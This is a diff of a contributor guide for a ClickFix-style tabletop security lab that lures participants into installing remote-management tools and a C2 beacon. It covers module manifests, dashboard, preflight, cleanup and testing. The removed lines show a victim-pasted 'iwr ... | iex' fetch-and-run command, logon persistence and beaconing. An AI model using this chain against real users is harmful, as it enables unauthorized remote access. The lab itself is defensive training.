@@ -1,110 +1,71 @@
-# Extending the TTX Lab — make it your own
+# Extending the ClickFix TTX lab
 
-A fork-and-customize guide for adding new RMM tools and adapting the lab.
-Everything here is optional — the lab works out of the box with the
-shipped tool modules (Splashtop, RustDesk, and the Beaconator C2 beacon).
+This guide is for contributors changing the exercise content, facilitator view, or supported modules. Start with the [README](README.md) for a working lab and the [facilitator overview](FACILITATOR_OVERVIEW.md) for the scenario and event legend. Keep changes in an authorized, resettable lab.
 
-## How the pieces fit (30-second tour)
+## Choose the part you are changing
 
-    ./setup.sh                host-side menu -> writes .env (RMM_TOOL=...)
-    docker compose up        passes RMM_TOOL into the container
-    entrypoint.sh             starts nginx + a cloudflared quick tunnel
-      |- select-rmm.sh        validates the tool, injects it into rmm.ps1
-      |- set-url.sh           bakes the fresh tunnel URL into the payloads
-    victim pastes command     iwr .../stage1.ps1 | iex
-      |- stage1.ps1            drops rmm.ps1 to disk + logon persistence
-          |- rmm.ps1           tool-agnostic loader: fetches install.ps1
-              |- ttx/rmm/<tool>/install.ps1   downloads payload, installs,
-                                               beacons progress home
+| Goal | Main files | Other places to review |
+| --- | --- | --- |
+| Change the participant page or exercise wording | `ttx/index.html` | [Facilitator overview](FACILITATOR_OVERVIEW.md), screenshots and participant instructions |
+| Change what the dashboard displays | `facilitator/index.html`, `facilitator/server.py` | `tests/test_facilitator.py`, event legend |
+| Add or change a module | `ttx/rmm/<id>/manifest`, `ttx/rmm/<id>/install.ps1` | `facilitator/prepare.py`, `preflight.sh`, dashboard status logic, cleanup script |
+| Add a deployment setting | `.env.example`, `docker-compose.yml`, `facilitator/prepare.py` | `facilitator/server.py` configuration fields, `preflight.sh`, README |
+| Change reset coverage | `cleanup-scripts/Remove-ClickFixTTX.ps1` | `Get-TTXArtifacts` in that same script, [cleanup guide](cleanup-scripts/README.md) |
 
-**Design rule:** tool-specific install behavior lives in `ttx/rmm/<tool>/`.
-The facilitator prepares served copies and injects configured values;
-`facilitator/prepare.py` contains the built-in modules' setting mappings.
+The repository keeps exercise delivery, facilitator display, and Windows reset separate. A change to one can still require matching updates elsewhere; use the checklist below before treating a new module or setting as complete.
 
-## Adding a new RMM tool
+## How the current build fits together
 
-### 1. Create the module folder
+| Component | Current responsibility |
+| --- | --- |
+| `setup.sh` | Lists module manifests and writes the chosen `RMM_TOOL` into `.env`. It preserves the other settings in that file. |
+| `preflight.sh` | Checks Docker, the selected manifest and installer script, the expected payload file, and the built-in modules' required settings. It does not know custom setting requirements automatically. |
+| `docker-compose.yml` | Passes `.env` values into the container, mounts operator module files read-only, and publishes the facilitator dashboard on host port 3000. |
+| `entrypoint.sh` | Prepares served copies, starts the web services and participant tunnel, activates the selected module, and applies the session URL. |
+| `facilitator/prepare.py` | Copies module source files into the served tree and replaces deployment values for the built-in modules. A new module's settings need an explicit mapping here. |
+| `ttx/select-rmm.sh` and `ttx/set-url.sh` | Set the active module in the served loader and update session URLs in served scripts. Module `install.ps1` files are included in URL rewriting. |
+| `facilitator/server.py` | Reads event requests from the web log, supplies dashboard data, and handles live module, configuration, difficulty, and evasion settings. |
+| `cleanup-scripts/Remove-ClickFixTTX.ps1` | Resets known Windows artifacts and checks for survivors through `Get-TTXArtifacts`. New modules are not covered automatically. |
 
-    mkdir ttx/rmm/<newtool>
+Module source files in the checkout remain unchanged when the container prepares a session. The container serves prepared copies. Settings changed in the dashboard update the running container and served copies; they do **not** write back to `.env`. After a container restart, `.env` supplies the initial deployment values and selected module again. Difficulty and evasion reset to Normal and Off.
 
-Use a short lowercase id, no spaces — it appears in URLs
-(`/ttx/rmm/<id>/...`), beacon names, and file names.
+## Adding a module: integration checklist
 
-### 2. Write the manifest: `ttx/rmm/<newtool>/manifest`
+The built-in module folders under `ttx/rmm/` show the current format. Keep a new module in its own `ttx/rmm/<id>/` folder and review each integration point below. This checklist describes repository wiring; it does not replace testing the selected product on a resettable VM.
 
-A shell key=value file read by `setup.sh` and `select-rmm.sh`:
+1. **Metadata:** provide a `manifest` with the fields below. The ID must match the folder name and use a simple lowercase identifier. The manifest is sourced by shell scripts, so treat it as trusted repository code rather than untrusted data.
+2. **Module behavior:** keep module-specific behavior in that folder's `install.ps1`. The shared loader supplies its common context, including the lab base URL, log, and event helper. Preserve Windows PowerShell 5.1 compatibility and ASCII text for scripts delivered to stock Windows PowerShell.
+3. **Deployment inputs:** if the module needs configuration beyond its payload file, add the setting to `.env.example` and Compose, map it in `facilitator/prepare.py`, decide whether it belongs in the dashboard's editable configuration, and add a relevant preflight check. Manifest discovery alone does none of this.
+4. **Observability:** define clear module event names and update dashboard interpretation only where the new events need a new status rule. Add the meanings and limits of those events to the [facilitator overview](FACILITATOR_OVERVIEW.md). An event should describe an observation, not claim verified access.
+5. **Reset:** add a clearly marked cleanup section to `cleanup-scripts/Remove-ClickFixTTX.ps1`. Include the new module's processes, services, paths, and Add/Remove Programs names in `Get-TTXArtifacts` so `-VerifyOnly` can detect what remains. Keep the cleanup guide current.
+6. **Validation:** check the manifest, payload presence, served-copy preparation, dashboard status, and reset behavior in an isolated lab. Run `python -m pytest tests/` and add focused tests for any new preparation, API, or status behavior.
 
-    TOOL_ID=screenconnect
-    DISPLAY_NAME="ScreenConnect Client (silent)"
-    PAYLOAD_FILE=client.msi
-    CHECK_PROCESS=ScreenConnectClient
-    README="Get the .msi from your ScreenConnect admin page"
+### Manifest fields
 
-- `TOOL_ID` — must match the folder name
-- `PAYLOAD_FILE` — the exact filename victims download; case-sensitive
-- `CHECK_PROCESS` — process name (no `.exe`) meaning "already installed"
-- `README` — shown by `setup.sh` when the payload is missing
+| Field | Meaning |
+| --- | --- |
+| `TOOL_ID` | Folder-matching identifier used by the selection logic. |
+| `DISPLAY_NAME` | Name shown in the setup menu and facilitator view. |
+| `PAYLOAD_FILE` | Filename expected in the module folder. Preflight requires it to be nonempty and checks `.exe`/`.msi` file signatures. |
+| `CHECK_PROCESS` | Process name used as module metadata and required by preflight. |
+| `README` | Short operator note shown when setup finds the payload missing. |
 
-### 3. Write the victim-side logic: `ttx/rmm/<newtool>/install.ps1`
+The menu and dashboard discover manifests automatically. A visible menu entry or a “payload present” label is **not** a complete integration check: configuration mapping, event interpretation, tests, and cleanup may still be missing. Keep deployment binaries and `.env` out of Git; the existing `.gitignore` covers `.msi` and `.exe` files under `ttx/rmm/*/`.
 
-Copy `ttx/rmm/rustdesk/install.ps1` as a template. It is **dot-sourced
-by `rmm.ps1`**, so these are already in scope — do NOT redefine them:
+## Changing the facilitator view or scenario
 
-- `$Base` (e.g. `https://x.trycloudflare.com/ttx`) — build every download
-  URL from it: `"$Base/rmm/<newtool>/<payload>"`
-- `$BeaconUrl`, `$Log`, and the `Beacon()` helper
+The dashboard's **Dashboard** tab shows status, available hosts, machine progress, and the event timeline. Its **Settings** tab contains module selection, deployment values, and script difficulty/evasion choices. The participant page in `ttx/index.html` is a separate surface. Update the appropriate surface and its explanatory text together; do not assume that a dashboard label proves a product connection. The [facilitator overview](FACILITATOR_OVERVIEW.md) documents what the current events actually establish.
 
-Conventions to keep:
+For new event types, review both the server parser in `facilitator/server.py` and the client-side progress rules in `facilitator/index.html`. The server reads `/beacon` requests from the web log; the dashboard groups them by reported machine name. The displayed Ready/Installed labels are computed from event names and may need adjustment for a new module. Exported CSV contains the event timeline, not a separate confirmation from the RMM product.
 
-- prefix every beacon name with your tool id
-  (`<newtool>-installed`, `<newtool>-notready`, ...)
-- on fatal errors, beacon first, then `return`
-- handle the "already running" case — skip the install but still do your
-  end-of-run reporting (see the rustdesk module for the pattern)
-- ASCII only, Windows PowerShell 5.1 syntax (victims run stock
-  Windows PowerShell, which parses non-BOM files as ANSI)
+The dashboard has no login or HTTPS and can return deployment values through its API. Keep port 3000 within the intended lab network when adding controls or data to this surface.
 
-### 4. Place the payload binary
+## Review before sharing a change
 
-Put it at `ttx/rmm/<newtool>/<PAYLOAD_FILE>` on the Docker host. The
-folder is mounted read-only and copied into the container on startup — `.gitignore` already
-covers `*.msi` / `*.exe` under `ttx/rmm/*/` (payloads are deployment-
-or team-bound and should never be committed).
+- Does the README still describe how to start and reach the lab?
+- Does the facilitator overview explain the new scenario or event without overstating what was verified?
+- Are any new deployment inputs represented consistently in `.env.example`, Compose, preparation, preflight, and the dashboard?
+- Does a reset on a test VM end with `-VerifyOnly` reporting `CLEAN`?
+- Do the automated tests pass, and do all relative Markdown links point to files that exist?
 
-### 5. Extend the Windows cleanup script
-
-Add a clearly marked section for the new tool in
-`cleanup-scripts/Remove-ClickFixTTX.ps1`. Add its processes, services, paths,
-and Add/Remove Programs names to `Get-TTXArtifacts` so `-VerifyOnly` checks
-for anything left after cleanup. Keep the script compatible with Windows
-PowerShell 5.1 and test the cleanup on a resettable VM.
-
-### 6. Test it
-
-    ./setup.sh                                  # your tool appears in the menu
-    docker compose up -d --build
-    URL=$(docker logs ttx-lab | grep -oE 'https://[a-z0-9-]+\.trycloudflare\.com' | head -1)
-    curl -I $URL/ttx/rmm/<newtool>/<payload>    # 200 = payload served
-
-Then paste the command on a test victim and watch for your beacons:
-`docker logs -f ttx-lab`.
-
-## Customizing the other parts
-
-| File | What people tweak |
-|---|---|
-| `ttx/index.html` | lure page look, copy behavior, F-key facilitator console, `DEFAULT_PAYLOAD` command |
-| `ttx/stage1.ps1` | dropped filename (`WindowsVerification.ps1`), task name, stage1 beacons |
-| `ttx/rmm.ps1` | loader fallback tool, loader beacons |
-| `.env` | `SPLASHTOP_DCODE` deployment code |
-| `.env` | `RUSTDESK_PASSWORD` |
-| `ttx/rmm/rustdesk/install.ps1` | `$ConfigString` (self-hosted/Pro) |
-| `.env` | `BEACONATOR_SERVER`, `BEACONATOR_PORT`, `BEACONATOR_ENCODING`, `BEACONATOR_INTERVAL` |
-| `ttx/set-url.sh` | add any NEW top-level payload file that hardcodes URLs (per-tool `install.ps1` files are already globbed) |
-| `nginx.conf` | log format for the beacon "console" |
-
-Conventions worth keeping when you fork: ASCII-only PowerShell, LF line
-endings for shell scripts, and the two placeholder systems —
-`__RMM_TOOL__` in the `$Tool` assignment in `rmm.ps1` (injected by
-`select-rmm.sh`) and
-`http://YOUR-HOST:8000` in payloads (rewritten by `set-url.sh`).
+See [LICENSE](LICENSE) for the project license. Operator-supplied third-party software retains its own license.
